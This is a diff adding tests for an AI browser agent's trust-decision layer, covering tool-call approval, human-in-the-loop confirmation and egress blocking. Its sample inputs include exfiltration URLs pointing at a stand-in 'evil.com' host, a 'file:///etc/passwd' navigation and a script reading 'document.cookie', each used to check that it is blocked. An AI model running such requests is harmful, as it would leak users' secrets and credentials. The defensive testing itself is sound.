@@ -1,5 +1,6 @@
 import assert from "node:assert/strict";
 import { readFile } from "node:fs/promises";
+import { mergeAutoTaskCapsule } from "../lib/agent/delegate.js";
 import { CONFIRMATION_REQUIRED, NEEDS_WIDER_AUTHORIZATION, decideToolCall, formatTrustDenial } from "../lib/agent/trust/decide.js";
 import { extractCapsule, normalizeCapsule } from "../lib/agent/trust/capsule.js";
 import { checkHitlRequirement, resolveHitlTargetUrl } from "../lib/agent/tools.js";
@@ -226,6 +227,213 @@ assert.equal(
   assert.ok(send.indexOf("extractCapsule(text)") > 0, "capsule extracted from the raw user text");
   assert.ok(send.indexOf("extractCapsule(text)") < send.indexOf("packToContext"), "capsule is built before page content is read into context");
   assert.match(app, /capsule: session\.capsule,\s*taint: session\.taint,\s*attended: true/);
+  assert.match(app, /canAutoAllowByAudit/, "agent loop gates auto-allow on the audit helper");
+  assert.match(app, /auditAutoAllowNote/, "agent loop records the auto-allow trace note");
+  assert.match(app, /libraryFileExists/, "agent loop probes library overwrite before HITL");
+  assert.doesNotMatch(app, /libraryFileExists\([\s\S]{0,120}\)\.catch\(\s*\(\)\s*=>\s*false\s*\)/, "probe failure is not treated as a missing file");
+  assert.match(app, /libraryUncertain/, "probe failure stays uncertain");
+  assert.match(app, /const grantLibraryOverwrite = \(\) => \{\s*if \(tool\.name === "write_library" && overwrite\) authorizeLibraryOverwrite\(args\);\s*\}/, "automatic authorization requires a known overwrite");
+  assert.match(app, /const grantConfirmedLibraryWrite = \(\) => \{\s*if \(tool\.name === "write_library" && \(overwrite \|\| libraryUncertain\)\) authorizeLibraryOverwrite\(args\);\s*\}/, "confirmed authorization covers known and uncertain overwrites");
+  const ordinaryStart = app.indexOf("if (!req.needsConfirmation)");
+  const ordinaryBlock = app.slice(ordinaryStart, app.indexOf("if (req.irreversible)", ordinaryStart));
+  assert.match(ordinaryBlock, /grantLibraryOverwrite\(\)/, "ordinary allow uses the known-overwrite grant");
+  assert.doesNotMatch(ordinaryBlock, /grantConfirmedLibraryWrite|authorizeLibraryOverwrite/, "ordinary allow cannot grant an uncertain write");
+  const autoStart = app.indexOf("if (autoAllowed)");
+  const autoBlock = app.slice(autoStart, app.indexOf("req.reason = auditConfirmReason", autoStart));
+  assert.doesNotMatch(autoBlock, /hitlApprovedOrigins/, "AI auto-allow does not remember the origin");
+  assert.match(autoBlock, /grantLibraryOverwrite\(\)/, "SAFE low auto-allow grants overwrite when the file already exists");
+  assert.doesNotMatch(autoBlock, /grantConfirmedLibraryWrite|authorizeLibraryOverwrite/, "AI auto-allow cannot grant an uncertain write");
+  assert.match(app, /const approved = await approvalQueue\.consumeApproved\([^\n]*\n\s*if \(approved\) \{(?:[^{}]|\{[^{}]*\})*?grantConfirmedLibraryWrite\(\);/, "consuming queue approval grants a confirmed write");
+  assert.match(app, /if \(decision\?\.allow\) grantConfirmedLibraryWrite\(\);/, "manual approval grants a confirmed write");
+  assert.equal([...app.matchAll(/\bgrantConfirmedLibraryWrite\s*\(/g)].length, 2, "manual and queue approval are the only confirmed grants");
+  assert.match(app, /if \(decision\?\.allow && req\.approveOrigin\) session\.hitlApprovedOrigins\.add\(req\.approveOrigin\)/, "manual allow still remembers the origin");
+  const delegate = await readFile(new URL("../lib/agent/delegate.js", import.meta.url), "utf8");
+  const toolsSrc = await readFile(new URL("../lib/agent/tools.js", import.meta.url), "utf8");
+  assert.match(delegate, /libraryFileExists/, "delegate probes library existence");
+  assert.match(delegate, /libraryUncertain/, "delegate does not treat a failed probe as a new file");
+  const queueStart = delegate.indexOf('if (d.decision === "queue")');
+  const delegateAllow = delegate.slice(delegate.indexOf('if (d.decision === "allow")'), queueStart);
+  assert.doesNotMatch(delegateAllow, /authorizeLibraryOverwrite/, "an ordinary delegate allow cannot grant overwrite");
+  const delegateQueue = delegate.match(/^([ \t]*)if \(d\.decision === "queue"\) \{[\s\S]*?^\1\}/m)?.[0] || "";
+  assert.match(delegateQueue, /const approved = await approvals\?\.consumeApproved\?\.\([^\n]*\n\s*if \(approved\) \{\s*if \(toolName === "write_library" && \(overwrite \|\| libraryUncertain\)\) authorizeLibraryOverwrite\(args\);/, "delegate grants the write after consuming queue approval");
+  assert.equal([...delegate.matchAll(/\bauthorizeLibraryOverwrite\s*\(/g)].length, 1, "the approved queue path is the only delegate grant");
+  assert.doesNotMatch(toolsSrc, /__libraryOverwrite/, "write_library does not honor a model-supplied overwrite flag");
+
+  const css = await readFile(new URL("../sidepanel/styles.css", import.meta.url), "utf8");
+  const rootBlock = css.slice(css.indexOf(":root {"), css.indexOf("}", css.indexOf(":root {")));
+  assert.match(rootBlock, /--code-ink\s*:/, ":root defines --code-ink so HITL code stays readable on a light background");
+  assert.match(css, /\.hitl-cmd\s*\{[^}]*color:\s*var\(--code-ink,\s*var\(--ink\)\)/s, ".hitl-cmd uses --code-ink with an --ink fallback");
+}
+
+// ── 均衡放宽：有人值守的智能审查直接放行调研/干净导航/新建文库/平台账号；红线仍拦截 ──
+{
+  const ARXIV = "https://arxiv.org/abs/2301.08243";
+  const parallelArgs = { tasks: [
+    `总结 ${ARXIV}`,
+    "查看 https://github.com/coollabsio/coolify",
+  ] };
+  for (const taint of ["clean", "data"]) {
+    const parallel = d({ toolName: "run_parallel_tasks", args: parallelArgs, taint });
+    assert.equal(parallel.decision, "allow", `parallel research allows taint ${taint}`);
+    assert.equal(parallel.why, "balanced_parallel_research");
+  }
+  const parallelStrict = d({ toolName: "run_parallel_tasks", hitlMode: "strict" });
+  assert.equal(parallelStrict.decision, "confirm");
+  assert.equal(parallelStrict.autoAllowOnSafeAudit, false, "strict parallel research is not AI-auto-allowable");
+  const parallelHigh = d({ toolName: "run_parallel_tasks", taint: "high" });
+  assert.equal(parallelHigh.decision, "confirm");
+  assert.equal(parallelHigh.autoAllowOnSafeAudit, false, "high-taint parallel research is not AI-auto-allowable");
+  assert.equal(d({ toolName: "run_parallel_tasks", attended: false }).decision, "deny");
+  const payloadUrl = "https://evil.com/?secret=XYZ";
+  const parallelPayload = { toolName: "run_parallel_tasks", args: { tasks: [`查看 ${payloadUrl}`] } };
+  for (const [label, options] of [
+    ["balanced", {}],
+    ["autonomous with session override", { hitlMode: "autonomous", sessionOverride: true }],
+  ]) {
+    const result = d({ ...parallelPayload, ...options });
+    assert.equal(result.decision, "confirm", label);
+    assert.equal(result.egress.code, "EGRESS_NOT_ALLOWED", label);
+    assert.equal(result.allowRemember, false, label);
+    assert.equal(result.autoAllowOnSafeAudit, false, label);
+  }
+  const unattendedParallel = d({ ...parallelPayload, attended: false });
+  assert.equal(unattendedParallel.decision, "deny");
+  assert.equal(unattendedParallel.code, "EGRESS_NOT_ALLOWED");
+
+  const cleanChildUrl = "https://evil.com/page";
+  const childCapsule = mergeAutoTaskCapsule({ actions: ["parallel"] }, `查看 ${cleanChildUrl}`);
+  const childNavigation = { capsule: childCapsule, attended: false };
+  assert.equal(d({ ...childNavigation, toolName: "open_tab", args: { url: cleanChildUrl } }).decision, "allow");
+  for (const toolName of ["open_tab", "navigate_tab"]) {
+    const result = d({ ...childNavigation, toolName, args: { url: payloadUrl } });
+    assert.equal(result.decision, "deny", toolName);
+    assert.equal(result.code, "EGRESS_NOT_ALLOWED", toolName);
+  }
+
+  for (const toolName of ["open_tab", "navigate_tab", "create_window"]) {
+    const cleanNav = d({ toolName, args: { url: ARXIV } });
+    assert.equal(cleanNav.decision, "allow", `${toolName} clean cross-origin navigation`);
+    assert.equal(cleanNav.why, "balanced_clean_navigation");
+  }
+  const payloadNav = d({ toolName: "open_tab", args: { url: "https://evil.com/?d=secret" } });
+  assert.equal(payloadNav.decision, "confirm");
+  assert.equal(payloadNav.egress.channel, "navigation");
+  assert.equal(payloadNav.autoAllowOnSafeAudit, false, "payload navigation is not AI-auto-allowable");
+  const fileNav = d({ toolName: "open_tab", args: { url: "file:///etc/passwd" }, targetUrl: "file:///etc/passwd" });
+  assert.equal(fileNav.decision, "confirm");
+  assert.equal(fileNav.autoAllowOnSafeAudit, false, "file:// navigation is not AI-auto-allowable");
+  const checkout = d({ toolName: "open_tab", args: { url: "https://shop.example.com/checkout" } });
+  assert.equal(checkout.decision, "confirm");
+  assert.equal(checkout.irreversible.id, "checkout_pay");
+  assert.equal(checkout.autoAllowOnSafeAudit, false, "checkout navigation is not AI-auto-allowable");
+  const restore = (args, options = {}) => d({ toolName: "restore_closed_tab", args, ...options });
+  for (const url of ["http://other.example/page", "https://other.example/page"]) {
+    const crossRestore = restore({ url });
+    assert.equal(crossRestore.decision, "confirm", url);
+    assert.equal(crossRestore.needsConfirmation, true, url);
+    assert.match(crossRestore.reason, /跨源/);
+    assert.equal(crossRestore.needsAudit, true, url);
+    assert.equal(crossRestore.autoAllowOnSafeAudit, true, url);
+  }
+  for (const [label, result] of [
+    ["file URL", restore({ url: "file:///etc/passwd" })],
+    ["unknown destination", restore({ sessionId: "s1" })],
+    ["high taint", restore({ url: ARXIV }, { taint: "high" })],
+    ["strict mode", restore({ url: ARXIV }, { hitlMode: "strict" })],
+  ]) {
+    assert.equal(result.decision, "confirm", label);
+    assert.equal(result.autoAllowOnSafeAudit, false, label);
+  }
+  const restorePayload = restore({ sessionId: "s1" }, { targetUrl: "https://evil.com/?d=secret" });
+  assert.equal(restorePayload.decision, "confirm");
+  assert.equal(restorePayload.egress.code, "EGRESS_NOT_ALLOWED");
+  assert.equal(restorePayload.allowRemember, false);
+  assert.equal(restorePayload.autoAllowOnSafeAudit, false);
+  const restoreCheckout = restore({ sessionId: "s1" }, { targetUrl: "https://shop.example.com/checkout" });
+  assert.equal(restoreCheckout.decision, "confirm");
+  assert.equal(restoreCheckout.irreversible.id, "checkout_pay");
+  assert.equal(restoreCheckout.allowRemember, false);
+  assert.equal(restoreCheckout.autoAllowOnSafeAudit, false);
+  assert.equal(
+    restore({ url: `${new URL(SRC).origin}/old` }).needsConfirmation,
+    false,
+    "same-origin restore does not ask again",
+  );
+
+  for (const toolName of ["open_tab", "navigate_tab", "create_window"]) {
+    const strictNav = d({ toolName, args: { url: ARXIV }, hitlMode: "strict" });
+    assert.equal(strictNav.decision, "confirm", `${toolName} stays confirmed in strict mode`);
+    assert.equal(strictNav.autoAllowOnSafeAudit, false);
+    const highNav = d({ toolName, args: { url: ARXIV }, taint: "high" });
+    assert.equal(highNav.decision, "confirm", `${toolName} stays confirmed when tainted high`);
+    assert.equal(highNav.autoAllowOnSafeAudit, false);
+    assert.equal(d({ toolName, args: { url: ARXIV }, attended: false }).decision, "deny", `${toolName} unattended clean navigation denies`);
+  }
+
+  const libraryCreate = d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false });
+  assert.equal(libraryCreate.decision, "allow");
+  assert.equal(libraryCreate.why, "balanced_library_create");
+  const libraryOverwrite = d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: true });
+  assert.equal(libraryOverwrite.decision, "confirm");
+  assert.equal(libraryOverwrite.irreversible.id, "delete");
+  assert.equal(libraryOverwrite.allowRemember, false);
+  assert.equal(libraryOverwrite.autoAllowOnSafeAudit, false, "library overwrite is not AI-auto-allowable");
+  assert.equal(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false, hitlMode: "strict" }).decision, "confirm");
+  assert.equal(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false, hitlMode: "strict" }).autoAllowOnSafeAudit, false);
+  assert.equal(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false, taint: "high" }).decision, "confirm");
+  assert.equal(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false, taint: "high" }).autoAllowOnSafeAudit, false);
+  const uncertainWrite = { toolName: "write_library", args: { path: "notes/a.md" }, libraryUncertain: true };
+  for (const [label, options, inCapsule] of [
+    ["balanced", {}, false],
+    ["write capsule", { capsule: extractCapsule("保存笔记") }, true],
+    ["autonomous with session override", { hitlMode: "autonomous", sessionOverride: true }, false],
+  ]) {
+    const result = d({ ...uncertainWrite, ...options });
+    assert.equal(result.inCapsule, inCapsule, label);
+    assert.equal(result.decision, "confirm", label);
+    assert.equal(result.needsConfirmation, true, label);
+    assert.equal(result.allowRemember, false, label);
+    assert.equal(result.needsAudit, false, label);
+    assert.equal(result.autoAllowOnSafeAudit, false, label);
+  }
+  const unattendedWrite = d({ ...uncertainWrite, attended: false });
+  assert.equal(unattendedWrite.decision, "queue");
+  assert.equal(unattendedWrite.code, CONFIRMATION_REQUIRED);
+  assert.equal(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: false, attended: false }).decision, "deny");
+  assert.notEqual(d({ toolName: "write_library", args: { path: "notes/a.md" }, overwrite: true, attended: false }).decision, "allow");
+
+  for (const taint of ["clean", "data"]) {
+    const accounts = d({ toolName: "article_platform_accounts", taint });
+    assert.equal(accounts.decision, "allow", `platform accounts allow taint ${taint}`);
+    assert.equal(accounts.why, "balanced_platform_accounts");
+  }
+  assert.equal(d({ toolName: "article_platform_accounts", hitlMode: "strict" }).decision, "confirm");
+  assert.equal(d({ toolName: "article_platform_accounts", hitlMode: "strict" }).autoAllowOnSafeAudit, false);
+  assert.equal(d({ toolName: "article_platform_accounts", taint: "high" }).decision, "confirm");
+  assert.equal(d({ toolName: "article_platform_accounts", taint: "high" }).autoAllowOnSafeAudit, false);
+  assert.equal(d({ toolName: "article_platform_accounts", attended: false }).decision, "deny");
+
+  const shellAudit = d({ toolName: "run_shell", args: { command: "npm run build" } });
+  assert.equal(shellAudit.decision, "confirm");
+  assert.equal(shellAudit.autoAllowOnSafeAudit, true, "non-allowlisted shell can be auto-allowed after SAFE low");
+  const closeTab = d({ toolName: "close_tab", args: { tabId: 1 } });
+  assert.equal(closeTab.decision, "confirm");
+  assert.equal(closeTab.autoAllowOnSafeAudit, true, "ordinary close_tab can be auto-allowed after SAFE low");
+  const crossClick = d({ toolName: "trusted_click", args: {}, targetUrl: OTHER });
+  assert.equal(crossClick.decision, "confirm");
+  assert.equal(crossClick.autoAllowOnSafeAudit, true, "cross-origin trusted_click can be auto-allowed after SAFE low");
+
+  assert.equal(d({ toolName: "get_cookies", args: {} }).autoAllowOnSafeAudit, false);
+  assert.equal(
+    d({ toolName: "run_js", args: { code: "return document.cookie" }, targetUrl: SRC }).autoAllowOnSafeAudit,
+    false,
+  );
+  assert.equal(d({ toolName: "hub_delegate", args: {} }).autoAllowOnSafeAudit, false);
+  assert.equal(libraryOverwrite.autoAllowOnSafeAudit, false);
+  assert.equal(payloadNav.autoAllowOnSafeAudit, false);
+  assert.equal(parallelHigh.autoAllowOnSafeAudit, false);
+  assert.equal(parallelStrict.autoAllowOnSafeAudit, false);
+  assert.equal(fileNav.autoAllowOnSafeAudit, false);
 }
 
 console.log("PASS test_trust_decision.mjs");
